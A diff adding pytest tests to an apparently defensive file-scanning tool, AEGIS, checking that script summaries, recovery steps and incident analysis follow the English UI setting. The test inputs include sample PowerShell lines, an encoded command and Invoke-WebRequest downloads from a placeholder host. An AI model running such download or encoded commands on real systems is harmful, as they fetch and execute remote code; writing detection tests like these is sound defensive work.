@@ -337,6 +337,46 @@ def test_rule_fallback_uses_english_for_english_ui(monkeypatch):
     assert result.action_steps == ["No additional action is needed based on the current scan."]
 
 
+def test_static_script_and_recovery_text_use_english_for_english_ui():
+    from app.services.brain import build_post_click_steps, summarize_script_behavior
+
+    summary = summarize_script_behavior("payload.ps1", "Invoke-WebRequest https://example.invalid/a", language="en")
+    assert summary.startswith("Script behavior summary")
+    assert "remote download" in summary
+    assert build_post_click_steps("file", 75, language="en")[0].startswith("If you ran this file")
+
+
+def test_assistant_rule_fallback_uses_selected_language(monkeypatch):
+    import app.services.brain as brain
+
+    monkeypatch.setattr(
+        brain,
+        "get_setting",
+        lambda key, default=None: False if key == "cloud_ai_consent" else "en" if key == "ui_language" else default,
+    )
+    reply, provider = brain.answer_security_question("How does prompt injection protection work?", None)
+    assert provider == "rule_fallback"
+    assert "AEGIS uses three safeguards" in reply
+
+
+def test_background_incident_uses_saved_ui_language(monkeypatch, tmp_path):
+    test_db = tmp_path / "background-language.db"
+    monkeypatch.setattr(app_config, "DB_PATH", test_db)
+    app_db.init_db()
+    app_db.set_setting("ui_language", "en")
+
+    from app.services.incident_service import run_incident_pipeline
+
+    scan = scan_file_bytes(
+        "payload.ps1",
+        b"powershell -EncodedCommand VEVTVA==\nInvoke-WebRequest https://example.invalid/payload",
+    )
+    incident = run_incident_pipeline(scan, source="background_language_test")
+    assert incident.analysis_language == "en"
+    assert incident.post_click_steps[0].startswith("If you ran this file")
+    assert incident.script_summary.startswith("Script behavior summary")
+
+
 def test_cloud_prompt_uses_english_when_requested(monkeypatch):
     import httpx
     import app.services.brain as brain
@@ -444,6 +484,7 @@ def test_security_analytics_returns_two_week_series_and_uses_ui_language(monkeyp
     monkeypatch.setattr(api_incidents, "summarize_security_analytics", insight)
     response = TestClient(app).get("/api/reports/analytics", headers={"X-Aegis-Language": "en"})
     assert response.status_code == 200
+    assert app_db.get_setting("ui_language") == "en"
     payload = response.json()
     assert payload["window_days"] == 14
     assert len(payload["daily"]) == 14
